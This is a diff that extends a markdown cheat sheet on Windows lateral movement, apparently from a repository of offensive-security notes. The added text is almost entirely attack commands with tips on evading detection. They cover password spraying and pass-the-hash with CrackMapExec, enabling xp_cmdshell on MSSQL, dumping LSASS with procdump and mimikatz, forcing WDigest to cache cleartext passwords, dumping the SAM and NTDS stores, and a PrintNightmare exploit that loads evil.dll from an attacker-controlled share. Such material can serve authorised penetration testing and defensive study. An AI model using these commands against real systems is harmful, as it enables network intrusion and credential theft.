@@ -20,12 +20,14 @@
 
 ```bash
 # Test access
-crackmapexec smb <target> -u user -p pass
-crackmapexec smb <target> -u user -H :NTLMHASH
+crackmapexec smb <target> -u user -p pass                       # login test
+crackmapexec smb <target> -u user -H :NTLMHASH                  # pass-the-hash
+crackmapexec smb <target> -u <user> -p <pass> -x "whoami"       # command execution
+crackmapexec smb <subnet>/24 -u <user> -p <pass> --local-auth   # spray with local creds
 
 # Command execution variants (quietest to loudest)
-impacket-wmiexec domain/user:pass@<target>            # WMI — no service/file created
-impacket-smbexec domain/user:pass@<target>            # SMB named pipe exec
+impacket-wmiexec domain/user:pass@<target>            # WMI — no service/file created; medium noise
+impacket-smbexec domain/user:pass@<target>            # SMB named pipe exec; lower noise
 impacket-atexec domain/user:pass@<target> "cmd"       # scheduled task (auto-deleted)
 impacket-psexec domain/user:pass@<target>             # SYSTEM via service creation (loud)
 
@@ -43,6 +45,7 @@ crackmapexec smb <subnet>/24 -u Administrator -H :NTLM --local-auth
 
 ```bash
 # Port 5985 (HTTP) or 5986 (HTTPS)
+# evil-winrm (5985/5986 open, user in Remote Management Users)
 evil-winrm -i <target> -u user -p pass
 evil-winrm -i <target> -u user -H <ntlm_hash>   # pass-the-hash
 
@@ -115,6 +118,87 @@ Invoke-WmiMethod -ComputerName <target> -Class Win32_Process -Name Create -Argum
 
 # wmicexec via impacket (Linux)
 impacket-wmiexec domain/user:pass@<target> "powershell -enc <b64_cmd>"
+```
+
+---
+
+## MSSQL lateral movement
+
+```bash
+# Enumerate SQL instances via PowerUpSQL
+Import-Module .\PowerUpSQL.ps1
+Get-SQLInstanceDomain
+
+# Login and enable xp_cmdshell
+Get-SQLQuery -Instance "<host>,1433" -username "domain\user" -password "pass" -query 'Select @@version'
+
+# impacket mssqlclient
+impacket-mssqlclient domain.local/user:pass@<target> -windows-auth
+SQL> enable_xp_cmdshell
+SQL> xp_cmdshell whoami
+```
+
+BloodHound Cypher query for SQL admin paths:
+```cypher
+MATCH p1=shortestPath((u1:User)-[r1:MemberOf*1..]->(g1:Group)) MATCH p2=(u1)-[:SQLAdmin*1..]->(c:Computer) RETURN p2
+```
+
+See `offensive-tools/windows/netexec/`, `offensive-tools/windows/evil-winrm/`, `offensive-tools/windows/impacket/`.
+
+---
+
+## Credential extraction (post local-admin)
+
+Once local admin on a host, dump credentials to pivot further.
+
+```bash
+# LSASS dump via procdump (SysInternals — less suspicious than mimikatz on disk)
+procdump64.exe -ma lsass.exe C:\Windows\Temp\lsass.dmp
+# Parse offline with mimikatz
+.\mimikatz.exe "sekurlsa::minidump lsass.dmp" "sekurlsa::logonpasswords" "exit"
+
+# Mimikatz live (requires SeDebugPrivilege)
+.\mimikatz.exe "privilege::debug" "sekurlsa::logonpasswords" "exit"
+
+# Credential Manager stored creds
+.\mimikatz.exe "privilege::debug" "sekurlsa::credman" "exit"
+# or: vault::cred
+
+# Enable WDigest cleartext caching (requires reboot or new logon)
+reg add HKLM\SYSTEM\CurrentControlSet\Control\SecurityProviders\WDigest /v UseLogonCredential /t REG_DWORD /d 1
+# After next logon, sekurlsa::logonpasswords will show cleartext passwords
+
+# Registry SAM/SYSTEM/SECURITY dump (offline cracking — avoids touching LSASS)
+reg.exe save hklm\sam C:\Windows\Temp\sam.save
+reg.exe save hklm\system C:\Windows\Temp\system.save
+reg.exe save hklm\security C:\Windows\Temp\security.save
+# Crack offline:
+impacket-secretsdump -sam sam.save -system system.save -security security.save LOCAL
+
+# LSA Secrets — high-value targets (from SECURITY + SYSTEM hive dump above):
+#   DefaultPassword  → AutoLogon plaintext credential (check Winlogon registry first)
+#   $MACHINE.ACC     → machine account NTLM hash (useful for S4U, relay)
+#   _SC_<svcname>    → service account passwords
+#   DPAPI_SYSTEM     → DPAPI master key decryption
+#   NL$KM            → cached domain logon encryption key
+# Check AutoLogon before hive dump (faster):
+reg query "HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Winlogon" /v DefaultPassword
+reg query "HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Winlogon" /v DefaultUserName
+reg query "HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Winlogon" /v DefaultDomainName
+
+# CrackMapExec — remote credential dump (SAM, LSA, NTDS)
+crackmapexec smb <target> -u admin -p pass --sam       # local SAM hashes
+crackmapexec smb <target> -u admin -p pass --lsa       # LSA secrets (includes DefaultPassword)
+crackmapexec smb <dc_ip> -u admin -p pass --ntds       # NTDS.dit (DA required)
+```
+
+---
+
+## PrintNightmare (CVE-2021-34527)
+
+```bash
+impacket-rpcdump <target> | grep -i spoolsv  # verify spooler
+python3 CVE-2021-34527.py domain.local/user:pass@<target> '\\<attacker_ip>\share\evil.dll'
 ```
 
 ---
